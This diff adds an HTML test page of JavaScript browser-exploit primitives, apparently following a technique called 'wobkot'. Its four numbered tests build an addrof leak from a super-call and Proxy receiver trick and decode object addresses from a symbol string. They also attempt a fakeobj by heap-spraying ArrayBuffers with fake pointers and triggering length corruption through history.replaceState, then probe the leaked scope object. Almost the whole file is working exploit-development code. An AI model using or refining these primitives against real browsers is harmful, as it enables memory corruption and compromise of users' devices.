@@ -1,0 +1,360 @@
+<!DOCTYPE html>
+<html><head><title>v107 wobkot primitives</title>
+<style>body{background:#000;color:#0f0;font:11px monospace;white-space:pre-wrap;word-break:break-all}</style>
+</head><body>
+<div id="out"></div>
+<script>
+var o = document.getElementById('out');
+var l = '';
+function p(s) { l += s + '\n'; o.textContent = l; }
+p('BUILD:v107 wobkot addrof+fakeobj on 14.04');
+
+// ========================================================
+// T1: Super-call + Proxy addrof (exact wobkot technique)
+// ========================================================
+p('');
+p('=== T1: wobkot addrof ===');
+(function() {
+  try {
+    class Leaker {
+      leak() {
+        return super.foo;
+      }
+    }
+
+    Leaker.prototype.__proto__ = new Proxy(
+      {},
+      {
+        get: function(target, propertyName, receiver) {
+          return receiver;
+        },
+      },
+    );
+
+    var extractedLeak = Leaker.prototype.leak;
+    p('T1a: extracted leak method');
+
+    // Call leak() without a receiver — this should return an internal scope object
+    var scope;
+    try {
+      scope = (function() { return extractedLeak(); })();
+      p('T1b: scope = ' + typeof scope + ' val=' + String(scope).substring(0, 60));
+    } catch(e) {
+      p('T1b: leak() threw: ' + e.message);
+      // Try arrow function wrapper like wobkot
+      try {
+        scope = (function() { return extractedLeak; })()();
+        p('T1b2: scope via alt = ' + typeof scope + ' val=' + String(scope).substring(0, 60));
+      } catch(e2) {
+        p('T1b2: also threw: ' + e2.message);
+      }
+    }
+
+    if (scope !== undefined && scope !== null) {
+      p('T1c: scope type = ' + typeof scope);
+      p('T1c: scope constructor = ' + (scope.constructor ? scope.constructor.name : 'none'));
+
+      try {
+        var props = Object.getOwnPropertyNames(scope);
+        p('T1c: scope own props = ' + props.length + ': ' + props.slice(0, 10).join(','));
+      } catch(e) { p('T1c: getOwnPropertyNames err: ' + e.message.substring(0,60)); }
+
+      // Now try the full addrof technique
+      var testObj1 = {marker: 0xCAFEBABE};
+      var testObj2 = {marker: 0xDEADBEEF};
+      var testAB = new ArrayBuffer(64);
+
+      var getter = function() {};
+      for (var i = 0; i < 0x10000; i++) {
+        getter[i] = i;
+      }
+      getter[0] = testObj1;
+      getter[1] = testObj2;
+      getter[2] = testAB;
+
+      try {
+        Object.defineProperty(scope, 'a', { get: getter, configurable: true });
+        p('T1d: defined getter on scope');
+
+        var leakResult = scope.a;
+        p('T1e: scope.a type = ' + typeof leakResult);
+        p('T1e: scope.a = ' + String(leakResult).substring(0, 100));
+
+        if (typeof leakResult === 'symbol') {
+          var leakSymbol = Object(leakResult);
+          var leakStr = leakSymbol.toString().slice(7);
+          p('T1f: symbol description len = ' + leakStr.length);
+
+          // Extract pointer bytes
+          var view = new DataView(new ArrayBuffer(8));
+          for (var idx = 0; idx < 3; idx++) {
+            for (var j = 0; j < 4; j++) {
+              var c = leakStr.charCodeAt(idx * 4 + j);
+              view.setUint8(j * 2, c & 0xff);
+              view.setUint8(j * 2 + 1, c >> 8);
+            }
+            var lo = view.getUint32(0, true);
+            var hi = view.getUint32(4, true);
+            var hex = '0x' + ('00000000' + hi.toString(16)).slice(-8) + ('00000000' + lo.toString(16)).slice(-8);
+            p('T1f: obj[' + idx + '] addr = ' + hex);
+          }
+          p('T1g: ADDROF WORKS!!!');
+        } else {
+          p('T1e: NOT a symbol — addrof technique failed');
+          p('T1e: trying toString: ' + leakResult.toString().substring(0, 100));
+        }
+      } catch(e) {
+        p('T1d: defineProperty or access err: ' + e.message.substring(0,80));
+      }
+    } else {
+      p('T1c: scope is ' + scope + ' — super+Proxy trick returned nothing');
+    }
+  } catch(e) {
+    p('T1 err: ' + e.message.substring(0,80));
+    p('T1 stack: ' + (e.stack || '').substring(0,200));
+  }
+})();
+
+// ========================================================
+// T2: history.replaceState fakeobj (exact wobkot technique)
+// ========================================================
+p('');
+p('=== T2: wobkot fakeobj ===');
+(function() {
+  try {
+    // Check if history.replaceState is available
+    if (typeof history === 'undefined' || typeof history.replaceState !== 'function') {
+      p('T2: history.replaceState not available');
+      return;
+    }
+    p('T2a: history.replaceState available');
+
+    // Test basic replaceState
+    try {
+      history.replaceState({test: 1}, '');
+      var state = history.state;
+      p('T2b: basic replaceState works, state.test = ' + state.test);
+    } catch(e) {
+      p('T2b: basic replaceState err: ' + e.message.substring(0,60));
+      return;
+    }
+
+    // Test circular reference handling
+    try {
+      var circ = [1, 2];
+      circ[2] = circ; // self-reference
+      history.replaceState(circ, '');
+      var cstate = history.state;
+      p('T2c: circular replaceState works, len=' + cstate.length);
+      p('T2c: cstate[2] is array: ' + Array.isArray(cstate[2]));
+      p('T2c: cstate[2] === cstate: ' + (cstate[2] === cstate));
+    } catch(e) {
+      p('T2c: circular replaceState err: ' + e.message.substring(0,60));
+    }
+
+    // Test the full wobkot fakeobj technique
+    try {
+      var crafted = new Array(0x10000);
+      var spray = new Array(crafted.length - 3);
+
+      var i = 0;
+      spray[i++] = BigInt(1);
+      spray[i++] = new ArrayBuffer(0x400000); // 4MB
+      spray[i++] = new ArrayBuffer(0x400000); // 4MB
+      for (; i < spray.length; i++) {
+        spray[i] = {};
+      }
+
+      crafted[0] = spray;
+      crafted[1] = {};
+      crafted[2] = crafted; // self-reference!
+      crafted[crafted.length - 6] = -64000;
+
+      // Fill spray ArrayBuffers with known pattern
+      var spray_1_u32 = new Uint32Array(spray[1]);
+      var spray_2_u32 = new Uint32Array(spray[2]);
+
+      var testAddr = 0x41414141;
+      for (var j = 0; j < spray_1_u32.length; j += 2) {
+        spray_1_u32[j] = testAddr;
+        spray_1_u32[j + 1] = 0x00007fff;
+      }
+      spray_2_u32.set(spray_1_u32);
+
+      p('T2d: crafted array ready, len=' + crafted.length);
+      p('T2d: spray[1] filled with ' + spray_1_u32.length + ' u32s');
+
+      // The critical moment — serialize and deserialize
+      history.replaceState(crafted, '');
+      var corrupted = history.state;
+
+      p('T2e: corrupted.length = ' + corrupted.length);
+      p('T2e: expected 0x50001 (' + 0x50001 + ')');
+
+      if (corrupted.length === 0x50001) {
+        p('T2e: LENGTH CORRUPTION CONFIRMED!!! fakeobj is possible!');
+        p('T2e: corrupted[2] type = ' + typeof corrupted[2]);
+        p('T2e: corrupted[2] = ' + String(corrupted[2]).substring(0, 60));
+      } else if (corrupted.length === crafted.length) {
+        p('T2e: NO corruption — history.state properly handles self-reference');
+        p('T2e: corrupted[2] is array: ' + Array.isArray(corrupted[2]));
+      } else {
+        p('T2e: unexpected length ' + corrupted.length + ' — investigate');
+      }
+
+      // Clean up
+      history.replaceState(null, '');
+    } catch(e) {
+      p('T2d: fakeobj err: ' + e.message.substring(0,80));
+      p('T2d: stack: ' + (e.stack || '').substring(0,200));
+    }
+  } catch(e) {
+    p('T2 err: ' + e.message.substring(0,80));
+  }
+})();
+
+// ========================================================
+// T3: Scope object investigation (what does super.foo return?)
+// ========================================================
+p('');
+p('=== T3: Scope object deep probe ===');
+(function() {
+  try {
+    class Leaker2 {
+      leak() {
+        return super.foo;
+      }
+    }
+
+    Leaker2.prototype.__proto__ = new Proxy(
+      {},
+      {
+        get: function(target, prop, receiver) {
+          return receiver;
+        },
+      },
+    );
+
+    var leak2 = Leaker2.prototype.leak;
+
+    // Try multiple calling patterns
+    var results = [];
+
+    // Pattern 1: direct call
+    try {
+      var r = leak2();
+      results.push({pattern: 'direct', type: typeof r, val: String(r).substring(0, 40)});
+    } catch(e) {
+      results.push({pattern: 'direct', err: e.message.substring(0,40)});
+    }
+
+    // Pattern 2: call with undefined this
+    try {
+      var r2 = leak2.call(undefined);
+      results.push({pattern: 'call(undefined)', type: typeof r2, val: String(r2).substring(0, 40)});
+    } catch(e) {
+      results.push({pattern: 'call(undefined)', err: e.message.substring(0,40)});
+    }
+
+    // Pattern 3: call with null this
+    try {
+      var r3 = leak2.call(null);
+      results.push({pattern: 'call(null)', type: typeof r3, val: String(r3).substring(0, 40)});
+    } catch(e) {
+      results.push({pattern: 'call(null)', err: e.message.substring(0,40)});
+    }
+
+    // Pattern 4: call with object this
+    try {
+      var r4 = leak2.call({});
+      results.push({pattern: 'call({})', type: typeof r4, val: String(r4).substring(0, 40)});
+    } catch(e) {
+      results.push({pattern: 'call({})', err: e.message.substring(0,40)});
+    }
+
+    // Pattern 5: Reflect.apply
+    try {
+      var r5 = Reflect.apply(leak2, undefined, []);
+      results.push({pattern: 'Reflect.apply', type: typeof r5, val: String(r5).substring(0, 40)});
+    } catch(e) {
+      results.push({pattern: 'Reflect.apply', err: e.message.substring(0,40)});
+    }
+
+    // Pattern 6: bind(undefined)
+    try {
+      var r6 = leak2.bind(undefined)();
+      results.push({pattern: 'bind(undefined)', type: typeof r6, val: String(r6).substring(0, 40)});
+    } catch(e) {
+      results.push({pattern: 'bind(undefined)', err: e.message.substring(0,40)});
+    }
+
+    for (var k = 0; k < results.length; k++) {
+      var r = results[k];
+      if (r.err) {
+        p('T3: ' + r.pattern + ' -> ERROR: ' + r.err);
+      } else {
+        p('T3: ' + r.pattern + ' -> type=' + r.type + ' val=' + r.val);
+      }
+    }
+  } catch(e) {
+    p('T3 err: ' + e.message.substring(0,80));
+  }
+})();
+
+// ========================================================
+// T4: Try calling the scope as a function (wobkot does scope = leak()())
+// ========================================================
+p('');
+p('=== T4: Scope callable test ===');
+(function() {
+  try {
+    class Leaker3 {
+      leak() {
+        return super.foo;
+      }
+    }
+
+    Leaker3.prototype.__proto__ = new Proxy(
+      {},
+      {
+        get: function(target, prop, receiver) {
+          return receiver;
+        },
+      },
+    );
+
+    var leak3 = Leaker3.prototype.leak;
+
+    // wobkot does: const scope = (() => leak())();
+    // Which is: leak() returns something, then we call THAT as a function
+    var receiver = leak3();
+    p('T4a: receiver type = ' + typeof receiver);
+    p('T4a: receiver = ' + String(receiver).substring(0, 60));
+
+    if (typeof receiver === 'function') {
+      p('T4b: receiver IS callable');
+      try {
+        var scope = receiver();
+        p('T4b: scope type = ' + typeof scope);
+        p('T4b: scope = ' + String(scope).substring(0, 60));
+      } catch(e) {
+        p('T4b: calling receiver threw: ' + e.message.substring(0,60));
+      }
+    } else if (typeof receiver === 'object' && receiver !== null) {
+      p('T4b: receiver is object, not callable');
+      p('T4b: constructor = ' + (receiver.constructor ? receiver.constructor.name : 'none'));
+      // Maybe receiver IS the scope directly, and wobkot's (() => leak())() just calls the IIFE
+      // The result is just leak()
+      p('T4b: THIS IS THE SCOPE (wobkot wrapping is just IIFE style)');
+    } else {
+      p('T4b: receiver is ' + typeof receiver + ' = ' + receiver);
+    }
+  } catch(e) {
+    p('T4 err: ' + e.message.substring(0,80));
+    p('T4 stack: ' + (e.stack || '').substring(0,200));
+  }
+})();
+
+p('');
+p('=== ALL DONE ===');
+</script></body></html>
